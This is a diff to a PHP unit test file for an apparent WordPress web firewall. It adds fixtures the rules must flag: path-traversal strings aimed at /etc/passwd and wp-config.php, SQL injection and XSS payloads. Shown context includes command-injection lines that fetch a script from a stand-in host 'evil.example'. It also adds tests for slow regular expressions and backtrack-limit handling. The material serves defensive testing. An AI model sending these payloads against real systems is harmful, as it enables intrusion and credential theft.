@@ -41,6 +41,15 @@ final class FirewallRulesTest extends TestCase {
 			array( '../wp-config.php', 'lfi' ),
 			array( 'php://filter/convert.base64-encode/resource=index.php', 'lfi' ),
 			array( '/proc/self/environ', 'lfi' ),
+			array( '/etc//passwd', 'lfi' ),
+			array( '/etc/./passwd', 'lfi' ),
+			array( '/etc/.//./passwd', 'lfi' ),
+			array( '/proc//self/environ', 'lfi' ),
+			array( '..//..//config', 'lfi' ),
+			array( 'x/../../wp-content/../wp-config.php', 'lfi' ),
+			array( "x') || ( 'a' like 'a", 'sqli' ),
+			array( '<a href="x" title=\'y\' onclick = "z">', 'xss' ),
+			array( 'a/*b*/<script/*c*/>', 'xss' ),
 			array( '<?php system("id"); ?>', 'rce' ),
 			array( ';wget http://evil.example/x.sh', 'rce' ),
 			array( '$(curl http://evil.example)', 'rce' ),
@@ -110,5 +119,62 @@ final class FirewallRulesTest extends TestCase {
 		$this->assertNotNull( Rules::match( '/.git/config', Rules::path_rules() ) );
 		$this->assertNull( Rules::match( '/blog/2026/12/hello-world/', Rules::path_rules() ) );
 		$this->assertNull( Rules::match( '/wp-json/wp/v2/posts', Rules::path_rules() ) );
+	}
+
+	/**
+	 * Every pattern on 64 KB that are made to keep it busy.
+	 */
+	public function test_no_pattern_takes_long() {
+		$size   = 65536;
+		$starts = array(
+			"'or", "'or ", "' ", 'or 1=', 'or 1', 'union ', 'union all ', 'sleep(1', 'benchmark(1', 'concat(', 'updatexml ', 'into ', '; ', ';insert into a ', ';update a set b ', '< ', '<a ',
+			'<a onload ', '<a onload', 'javascript:a ', 'javascript:', '../', '../a', '/etc', '/etc/', '..//', '/./', 'etc/./', '` ', '$(', 'O:1:"a', '/*', '/* ', 'document ', 'eval( ', '${ ',
+			'/wp-config.php', '/.env.a', 'data:', "\0", '%25',
+		);
+		$rules  = array_merge( Rules::parameter_rules(), Rules::path_rules(), Rules::agent_rules() );
+		$rules  = array_column( $rules, null, 2 ); // Each pattern once.
+		$took   = array();
+		foreach ( $starts as $start ) {
+			foreach ( array( $start, $start . str_repeat( ' ', 300 ), $start . str_repeat( 'a', 300 ), $start . str_repeat( ' ', $size ), $start . str_repeat( 'a', $size ), $start . str_repeat( '1', $size ) ) as $unit ) {
+				$text = substr( str_repeat( $unit, (int) ceil( $size / strlen( $unit ) ) ), 0, $size );
+				foreach ( array( '', "='", '(' ) as $end ) {
+					foreach ( $rules as $rule ) {
+						$milliseconds = $this->time( $text . $end, $rule );
+						if ( $milliseconds > 100 ) {
+							$took[] = $rule[0] . ' on ' . substr( $unit, 0, 20 ) . $end . ': ' . $milliseconds;
+						}
+					}
+				}
+			}
+		}
+		$this->assertSame( array(), $took );
+	}
+
+	/**
+	 * Shortest of up to three attempts, because the computer may be busy with something else.
+	 *
+	 * @param string $text Text.
+	 * @param array  $rule Rule.
+	 * @return float Milliseconds.
+	 */
+	private function time( $text, array $rule ) {
+		$best = INF;
+		for ( $i = 0; $i < 3 && $best > 100; $i++ ) {
+			$began = microtime( true );
+			Rules::match( $text, array( $rule ) );
+			$best = min( $best, 1000 * ( microtime( true ) - $began ) );
+		}
+		return $best;
+	}
+
+	public function test_a_pattern_that_gives_up_has_not_found_nothing() {
+		$old = (string) ini_get( 'pcre.backtrack_limit' );
+		ini_set( 'pcre.backtrack_limit', '10' );
+		try {
+			$hit = Rules::match( str_repeat( 'ab', 1000 ) . 'c.', array( array( 'x', 'x', '/(*NO_JIT)(?:a|b|ab)*c$/' ) ) );
+			$this->assertSame( Rules::LIMIT, $hit['category'] );
+		} finally {
+			ini_set( 'pcre.backtrack_limit', $old );
+		}
 	}
 }
